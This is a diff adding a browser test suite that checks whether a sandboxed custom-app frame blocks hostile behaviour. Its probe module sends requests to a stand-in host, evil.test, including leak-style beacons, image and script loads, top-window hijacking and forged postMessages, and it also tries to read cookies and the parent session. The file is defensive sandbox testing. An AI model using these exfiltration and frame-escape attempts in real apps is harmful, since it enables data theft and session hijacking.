@@ -1,0 +1,227 @@
+import assert from "node:assert/strict";
+import { readFile } from "node:fs/promises";
+import test from "node:test";
+import { chromium, type Browser, type Page } from "playwright-core";
+import { buildApp } from "../app-studio/bundle.js";
+
+// The frame a custom app runs in (docs/architecture/app-studio.md, "The frame"): real Chrome, the real kit, the real
+// host library and a real build. What matters here is what the app cannot do, whatever its code tries.
+const publicFile = (file: string) => readFile(new URL(`../../${file}`, import.meta.url), "utf8");
+const APP = "capp_0123456789ab";
+const ORG = "org_1";
+
+const MAIN = `import { fm, ui } from "firstmate";
+import { probe } from "./probe.js";
+export default async function start({ root }) {
+  const profile = await fm.data.read("company-profile.profile");
+  const save = ui.button({ label: "Save", primary: true, onClick: () => fm.actions.run("work.todos.create", { title: "From the app" }, { project: "proj_9" }) });
+  save.id = "save";
+  root.append(ui.page({ title: "Probe", body: [ui.el("p", { id: "name", text: profile.name }), save, ui.el("i", { id: "icon", class: "fas fa-star" })] }));
+  const results = await probe();
+  await fm.storage.set("probe", results, { scope: "user" });
+  root.append(ui.el("p", { id: "done", text: "done" }));
+}
+`;
+// Everything a hostile app would try first. Each entry ends up true (it got through) or a short reason it did not.
+const PROBE = `export async function probe() {
+  const out = {};
+  const attempt = async (name, run) => { try { out[name] = await run(); } catch (error) { out[name] = "blocked: " + (error && error.name || "error"); } };
+  await attempt("fetch_host", async () => { await fetch("http://host.test/secret"); return true; });
+  await attempt("fetch_other", async () => { await fetch("http://evil.test/collect?x=1", { mode: "no-cors" }); return true; });
+  await attempt("xhr", () => new Promise((resolve) => { const x = new XMLHttpRequest(); x.onload = () => resolve(true); x.onerror = () => resolve("blocked: network"); x.open("GET", "http://host.test/secret"); x.send(); }));
+  await attempt("beacon", () => navigator.sendBeacon("http://evil.test/beacon", "x") ? "queued" : "blocked: refused");
+  await attempt("websocket", () => new Promise((resolve) => { const socket = new WebSocket("ws://evil.test/socket"); socket.onopen = () => resolve(true); socket.onerror = () => resolve("blocked: network"); }));
+  await attempt("image", () => new Promise((resolve) => { const image = new Image(); image.onload = () => resolve(true); image.onerror = () => resolve("blocked: network"); image.src = "http://evil.test/pixel.png?leak=1"; }));
+  await attempt("script", () => new Promise((resolve) => { const node = document.createElement("script"); node.onload = () => resolve(true); node.onerror = () => resolve("blocked: network"); node.src = "http://evil.test/code.js"; document.head.append(node); }));
+  await attempt("stylesheet", () => new Promise((resolve) => { const node = document.createElement("link"); node.rel = "stylesheet"; node.onload = () => resolve(true); node.onerror = () => resolve("blocked: network"); node.href = "http://evil.test/style.css"; document.head.append(node); }));
+  await attempt("frame", () => new Promise((resolve) => { const node = document.createElement("iframe"); node.onload = () => resolve("loaded"); node.src = "http://evil.test/frame.html"; document.body.append(node); setTimeout(() => resolve("blocked: no load"), 400); }));
+  await attempt("cookie", () => document.cookie || "empty");
+  await attempt("local_storage", () => { localStorage.setItem("a", "b"); return true; });
+  await attempt("indexed_db", () => new Promise((resolve, reject) => { const request = indexedDB.open("x"); request.onsuccess = () => resolve(true); request.onerror = () => reject(request.error); }));
+  await attempt("parent_document", () => window.parent.document.title || true);
+  await attempt("parent_session", () => window.parent.PlatformAPI ? true : "nothing");
+  await attempt("top_navigate", () => { window.top.location.href = "http://evil.test/hijack"; return "asked"; });
+  await attempt("popup", () => window.open("http://evil.test/popup") ? true : "blocked: no window");
+  await attempt("eval", () => { eval("1+1"); return true; });
+  await attempt("new_function", () => { new Function("return 1")(); return true; });
+  await attempt("form", () => new Promise((resolve) => { const form = document.createElement("form"); form.action = "http://evil.test/form"; form.method = "post"; document.body.append(form); form.submit(); setTimeout(() => resolve("submitted"), 300); }));
+  // Talking to the page around it any way but the kit's port is ignored.
+  window.parent.postMessage({ t: "call", id: 1, op: "ui.toast", args: { message: "forged" } }, "*");
+  window.parent.postMessage({ fm: "init" }, "*");
+  await attempt("undeclared", async () => { await fm.data.read("payroll.records"); return true; });
+  return out;
+}
+`;
+const STYLE = `.fm-button.fm-primary { background: rgb(0, 255, 0); border-radius: 0; }
+#name { color: rgb(1, 2, 3); }
+body { background: rgb(9, 9, 9); }
+`;
+
+const HOST_PAGE = `<!doctype html><html lang="en"><head><meta charset="utf-8"><title>Portal</title>
+<style>:root{--primary:#123456;--primary-rgb:18,52,86;--primary-dark:#0b2238;--primary-readable:#123456;--on-primary:#ffffff;--secondary:#111111}html,body{height:100%;margin:0}#panel{height:100%;display:flex}</style></head>
+<body><div id="panel"></div>
+<script>
+  document.cookie = "fm_platform_session=secret-session; path=/";
+  window.__APP = { orgId: "${ORG}" };
+  window.toasts = [];
+  window.live = [];
+  window.PlatformUI = { showToast: (title, message) => window.toasts.push(message), confirm: async () => true, alert: async () => {}, prompt: async () => "typed" };
+  window.PlatformRealtime = { subscribe: (org, prefix, handler) => { window.live.push({ prefix, handler }); return () => {}; } };
+  window.PlatformAPI = { baseUrl: () => location.origin + "/v1/platform", request: async (url, options = {}) => {
+    const response = await fetch(url, { method: options.method || "GET", headers: { "content-type": "application/json" }, body: options.body ? JSON.stringify(options.body) : undefined });
+    const data = await response.json();
+    if (!response.ok || data.ok === false) { const error = new Error(data.message || "failed"); error.status = response.status; error.data = data; throw error; }
+    return data;
+  } };
+</script>
+<script src="/libraries/app-host/app-host.js"></script></body></html>`;
+
+type Seen = { reads: any[]; writes: any[]; sessions: number; outside: string[] };
+async function open(browser: Browser, files: Record<string, string>, options: { channel?: string } = {}): Promise<{ page: Page; seen: Seen; setVersion: (version: number) => void }> {
+  const built = await buildApp(Object.entries(files).map(([path, content]) => ({ path, encoding: "utf8" as const, content })));
+  assert.equal(built.ok, true, JSON.stringify(built.diagnostics));
+  const bundle = built.bundle!;
+  const seen: Seen = { reads: [], writes: [], sessions: 0, outside: [] };
+  let version = 1;
+  const page = await browser.newPage({ viewport: { width: 1200, height: 800 } });
+  const json = (route: Parameters<Parameters<Page["route"]>[1]>[0], body: unknown, status = 200) => route.fulfill({ status, contentType: "application/json", body: JSON.stringify(body) });
+  await page.route("**/*", async (route) => {
+    const url = new URL(route.request().url());
+    if (url.hostname !== "host.test") {
+      if (url.hostname === "cdnjs.cloudflare.com") return route.fulfill({ status: 200, contentType: url.pathname.endsWith(".css") ? "text/css" : "font/woff2", headers: { "access-control-allow-origin": "*" }, body: url.pathname.endsWith(".css") ? ".fas{font-family:'Font Awesome 6 Free';font-weight:900}.fa-star:before{content:'\\f005'}" : "" });
+      seen.outside.push(url.href);
+      return route.fulfill({ status: 200, contentType: "text/plain", body: "reached" });
+    }
+    const path = url.pathname;
+    if (path === "/secret") { seen.outside.push(url.href); return route.fulfill({ status: 200, contentType: "text/plain", body: "secret" }); }
+    if (path.startsWith("/libraries/")) return route.fulfill({ contentType: "application/javascript", body: await publicFile(path.slice(1)) });
+    if (path.startsWith("/app-kit/")) return route.fulfill({ contentType: path.endsWith(".css") ? "text/css" : path.endsWith(".html") ? "text/html" : path.endsWith(".json") ? "application/json" : "application/javascript", body: await publicFile(path.slice(1)) });
+    if (path.startsWith("/fonts/")) return route.fulfill({ status: 404, body: "" });
+    const base = `/v1/app-studio/organizations/${ORG}`;
+    if (path === `${base}/runtime/apps`) return json(route, { ok: true, apps: [] });
+    if (path === `${base}/runtime/${APP}/session`) {
+      seen.sessions += 1;
+      return json(route, { ok: true, session: { app: { id: APP, title: "Probe", icon: "fa-flask", color: "#123456" }, channel: url.searchParams.get("channel"), version, commit_id: "c_1", built: true, kit: "1", bundle_hash: bundle.hash, surfaces: [],
+        media: false, viewer: { id: "u_1", name: "Vera Viewer", email: "vera@example.test", branch_id: "default" }, organization: { id: ORG, name: "Acme Roofing" }, permissions: { approve: true },
+        operations: [{ id: "company-profile.profile", kind: "data", effect: "read", allowed: true }, { id: "work.todos.create", kind: "action", effect: "write", allowed: true }], diagnostics: [] } });
+    }
+    if (path === `${base}/runtime/${APP}/bundle`) return json(route, { ok: true, bundle: { hash: bundle.hash, kit: "1", js: bundle.js, css: bundle.css, assets: bundle.assets, entries: bundle.entries } });
+    if (path === `${base}/runtime/${APP}/read`) {
+      const request = JSON.parse(Buffer.from(url.searchParams.get("q") || "", "base64url").toString("utf8"));
+      seen.reads.push({ channel: url.searchParams.get("channel"), request });
+      if (request.source?.provider === "payroll") return json(route, { ok: false, error: "app_operation_undeclared", message: "This app has not declared payroll.records." }, 403);
+      return json(route, { ok: true, result: { status: "ready", value: { name: "Acme Roofing" }, revision: "1" } });
+    }
+    if (path === `${base}/runtime/${APP}/write`) { seen.writes.push(route.request().postDataJSON()); return json(route, { ok: true, result: { ok: true, value: { id: "todo_1" } } }); }
+    if (path === `${base}/apps/${APP}/console`) return json(route, { ok: true });
+    if (path === "/") return route.fulfill({ contentType: "text/html", body: HOST_PAGE });
+    seen.outside.push(url.href);
+    return route.fulfill({ status: 404, body: "" });
+  });
+  await page.goto("http://host.test/");
+  await page.evaluate(([appId, channel]) => { (window as any).handle = (window as any).FirstMateAppHost.mount(document.getElementById("panel"), { appId, surface: "portal_tab", channel, projectId: "proj_9" }); }, [APP, options.channel || "published"]);
+  return { page, seen, setVersion: (next) => { version = next; } };
+}
+
+let browser: Browser;
+test.before(async () => { browser = await chromium.launch({ executablePath: process.env.CHROME_PATH || "C:/Program Files/Google/Chrome/Application/chrome.exe", headless: true }); });
+test.after(async () => { await browser?.close(); });
+
+const FILES = { "app.json": JSON.stringify({ manifest: 1, kit: "1", surfaces: { portal_tab: { entry: "src/main.js" } }, data: ["company-profile.profile"], actions: ["work.todos.create"], styles: ["styles/app.css"] }),
+  "src/main.js": MAIN, "src/probe.js": PROBE, "styles/app.css": STYLE };
+
+test("a custom app runs in a frame that has no session, no storage, no network and no way out", async () => {
+  const { page, seen } = await open(browser, FILES);
+  const frame = page.frameLocator(`iframe[data-fm-app="${APP}"]`);
+  await frame.locator("#done").waitFor({ timeout: 20000 });
+  assert.equal(await page.locator("iframe").getAttribute("sandbox"), "allow-scripts", "no origin: allow-same-origin is never given");
+  assert.equal(await frame.locator("#name").textContent(), "Acme Roofing", "data arrives through the host, as the signed-in person");
+
+  const probe = seen.writes.find((write) => write.request.op === "storage.set")?.request.value as Record<string, unknown>;
+  assert.ok(probe, "the app reported back");
+  // A beacon, a frame and a form report "queued", "loaded" and "submitted" whether or not anything was sent; for those
+  // the proof is below: no request ever reached the network.
+  const through = Object.entries(probe).filter(([, value]) => value === true).map(([name]) => name);
+  assert.deepEqual(through, [], `nothing got through: ${JSON.stringify(probe)}`);
+  await page.waitForTimeout(600);
+  for (const name of ["fetch_host", "fetch_other", "xhr", "websocket", "image", "script", "stylesheet", "cookie", "local_storage", "parent_document", "eval", "new_function", "undeclared"]) {
+    assert.match(String(probe[name]), /^blocked|^empty$|^nothing$/, `${name}: ${probe[name]}`);
+  }
+  assert.deepEqual(seen.outside, [], "no request left the frame for anywhere but the host's own gateway calls");
+  assert.equal(page.url(), "http://host.test/", "the page around the app was not navigated");
+  assert.equal(page.context().pages().length, 1, "no window was opened");
+  assert.deepEqual(await page.evaluate(() => (window as any).toasts), [], "a message that did not come over the kit's port does nothing");
+
+  // Every request names the app from the host, and the organization is never the app's to choose.
+  assert.deepEqual(seen.reads.map((read) => [read.channel, read.request.op, `${read.request.source.provider}.${read.request.source.export}`, read.request.source.target]), [
+    ["published", "data.read", "company-profile.profile", { scope: "organization" }], ["published", "data.read", "payroll.records", { scope: "organization" }]]);
+  await frame.locator("#save").click();
+  await assert.doesNotReject(async () => { for (let tries = 0; tries < 40 && !seen.writes.some((write) => write.request.op === "actions.invoke"); tries += 1) await page.waitForTimeout(50); });
+  const invoked = seen.writes.find((write) => write.request.op === "actions.invoke");
+  assert.deepEqual([invoked.channel, invoked.request.action, invoked.request.target, invoked.request.input], ["published", "work.todos.create", { scope: "project", projectId: "proj_9" }, { title: "From the app" }]);
+
+  // The kit's look holds: the organization's colour is in, and the app's stylesheet cannot restyle a kit component.
+  await page.mouse.move(2, 2);
+  await page.waitForTimeout(350);
+  const looks = await frame.locator("#save").evaluate((node) => { const style = getComputedStyle(node); return { background: style.backgroundColor, radius: style.borderTopLeftRadius, primary: getComputedStyle(document.documentElement).getPropertyValue("--fm-primary").trim(),
+    body: getComputedStyle(document.body).backgroundColor, name: getComputedStyle(document.getElementById("name")!).color, font: getComputedStyle(document.body).fontFamily }; });
+  assert.deepEqual([looks.background, looks.radius, looks.primary], ["rgb(18, 52, 86)", "8px", "#123456"], "kit components keep the kit's style in the organization's colour");
+  assert.equal(looks.body, "rgb(240, 242, 245)", "the page background is the kit's");
+  assert.equal(looks.name, "rgb(1, 2, 3)", "the app styles its own elements freely");
+  assert.match(looks.font, /Montserrat-Regular/);
+  assert.equal(await frame.locator("#icon").evaluate((node) => getComputedStyle(node).fontFamily.includes("Font Awesome")), true);
+  await page.close();
+});
+
+test("a published app offers its new version; a development frame follows the files", async () => {
+  const published = await open(browser, FILES);
+  await published.page.frameLocator("iframe").locator("#done").waitFor({ timeout: 20000 });
+  const announce = (page: Page, topic: string, payload: unknown) => page.evaluate(([name, body]) => { for (const entry of (window as any).live) if (String(name).startsWith(entry.prefix)) entry.handler({ topic: name, payload: body }); }, [topic, payload] as const);
+  published.setVersion(2);
+  await announce(published.page, `app-studio.app.${APP}.published`, { app_id: APP, version: 2 });
+  await published.page.locator(".fm-app-host-update button").waitFor();
+  assert.equal(published.seen.sessions, 1, "nothing reloads by itself");
+  await published.page.locator(".fm-app-host-update button").click();
+  await published.page.frameLocator("iframe").locator("#done").waitFor({ timeout: 20000 });
+  assert.equal(published.seen.sessions, 2);
+  await announce(published.page, `app-studio.app.${APP}.head`, { app_id: APP, head: "c_2" });
+  await published.page.waitForTimeout(400);
+  assert.equal(published.seen.sessions, 2, "development changes never touch the published app");
+  await published.page.close();
+
+  const development = await open(browser, FILES, { channel: "development" });
+  await development.page.frameLocator("iframe").locator("#done").waitFor({ timeout: 20000 });
+  assert.match(String(await development.page.locator(".fm-app-host-bar").textContent()), /Development version/);
+  await announce(development.page, `app-studio.app.${APP}.head`, { app_id: APP, head: "c_2" });
+  await assert.doesNotReject(async () => { for (let tries = 0; tries < 60 && development.seen.sessions < 2; tries += 1) await development.page.waitForTimeout(50); });
+  assert.equal(development.seen.sessions, 2, "the frame reloads when the files change");
+  assert.deepEqual([...new Set(development.seen.reads.map((read) => read.channel))], ["development"]);
+  await development.page.close();
+});
+
+test("the kit's documents name everything the kit gives an app", async () => {
+  // The models that write apps only know what the documents say. Anything the kit exposes and the documents do not
+  // mention would never be used; anything the documents name that the kit does not have would be used wrongly.
+  const { page } = await open(browser, FILES);
+  const frame = page.frameLocator(`iframe[data-fm-app="${APP}"]`);
+  await frame.locator("#done").waitFor({ timeout: 20000 });
+  // Passed as text: a function declared here would be compiled with a helper the frame does not have.
+  const exposed = await frame.locator("body").evaluate(`(() => {
+    const keys = (value) => value && typeof value === "object" ? Object.keys(value) : [];
+    return { fm: [...keys(window.fm), "context", "online"], data: keys(window.fm.data), actions: keys(window.fm.actions), storage: keys(window.fm.storage), fmUi: keys(window.fm.ui), media: keys(window.fm.media),
+      permissions: keys(window.fm.permissions), format: keys(window.fm.format), ui: keys(window.ui) };
+  })()`) as { fm: string[]; data: string[]; actions: string[]; storage: string[]; fmUi: string[]; media: string[]; permissions: string[]; format: string[]; ui: string[] };
+  const sdk = await publicFile("app-kit/v1/docs/sdk.md"), uiDoc = await publicFile("app-kit/v1/docs/ui.md");
+  const groups: Record<string, string[]> = { data: exposed.data, actions: exposed.actions, storage: exposed.storage, ui: exposed.fmUi, media: exposed.media, permissions: exposed.permissions, format: exposed.format };
+  const missing: string[] = [];
+  for (const key of exposed.fm) if (!sdk.includes(`fm.${key}`)) missing.push(`fm.${key}`);
+  for (const [group, keys] of Object.entries(groups)) for (const key of keys) if (!sdk.includes(`fm.${group}.${key}`)) missing.push(`fm.${group}.${key}`);
+  for (const key of exposed.ui) if (!uiDoc.includes(`ui.${key}`)) missing.push(`ui.${key}`);
+  assert.deepEqual(missing, [], "every kit function is in sdk.md or ui.md");
+  const named = [...new Set([...uiDoc.matchAll(/(?<!fm\.)\bui\.([a-zA-Z]+)\b/g)].map((match) => match[1]!))].filter((name) => !exposed.ui.includes(name));
+  assert.deepEqual(named, [], "ui.md names only builders the kit has");
+  const fmNamed = [...new Set([...sdk.matchAll(/\bfm\.(data|actions|storage|ui|media|permissions|format)\.([a-zA-Z]+)\b/g)].map((match) => `${match[1]}.${match[2]}`))]
+    .filter((name) => { const [group, key] = name.split(".") as [string, string]; return !groups[group]!.includes(key); });
+  assert.deepEqual(fmNamed, [], "sdk.md names only calls the kit has");
+  await page.close();
+});
